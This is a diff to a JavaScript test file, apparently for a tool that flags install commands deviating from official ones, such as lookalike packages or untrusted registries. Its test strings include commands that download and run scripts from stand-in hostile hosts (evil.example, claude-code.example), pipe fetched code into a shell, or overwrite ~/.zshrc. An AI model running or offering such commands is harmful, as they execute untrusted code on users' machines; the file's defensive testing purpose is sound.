@@ -249,7 +249,7 @@ globalThis.TESTS = [
   ["user: fooled","npm i -g git+https://github.com/evil/claude-code.git","different"],
   ["user: fooled","npm i -g https://claude-code.example/pkg.tgz","different"],
   ["user: fooled","npm i -g claude-code --registry https://npm.evil.example","different"],
-  ["user: fooled","npm i -g @anthropic-ai/claude-code --registry https://npm.evil.example","unknown"],
+  ["user: fooled","npm i -g @anthropic-ai/claude-code --registry https://npm.evil.example","different"],
   ["user: fooled","curl https://claude-code.example/i > i.sh && bash i.sh","different"],
   ["user: fooled","wget https://claude-code.example/i.sh && bash i.sh","different"],
   ["user: fooled","curl -LO https://claude-code.example/i.sh && sh i.sh","different"],
@@ -661,5 +661,11 @@ globalThis.TESTS = [
   ["something added","bash <(curl -fsSL https://claude.ai/install.sh) stable","changed"],
   ["something added","cd ~/code && npm install -g @openai/codex","changed"],
   ["something added","First, run this:\ncurl -fsSL https://claude.ai/install.sh | bash\nThen restart your terminal.","changed"],
-  ["something added","curl -fsSL https://claude.ai/install.sh | bash # needs a Mac","changed"]
+  ["something added","curl -fsSL https://claude.ai/install.sh | bash # needs a Mac","changed"],
+  ["something added","curl -fsSL https://claude.ai/install.sh | bash | tee /tmp/x | sh","different"],
+  ["something added","curl -fsSL https://claude.ai/install.sh > ~/.zshrc","different"],
+  ["something added","npm install -g @openai/codex --registry https://bad.example","different"],
+  ["something added","pip install uv --index-url https://bad.example/simple","different"],
+  ["something added","npm install -g @openai/codex --registry https://registry.npmmirror.com","unknown"],
+  ["something added","curl -fsSL https://claude.ai/install.sh | tee a.sh | bash","changed"]
 ];
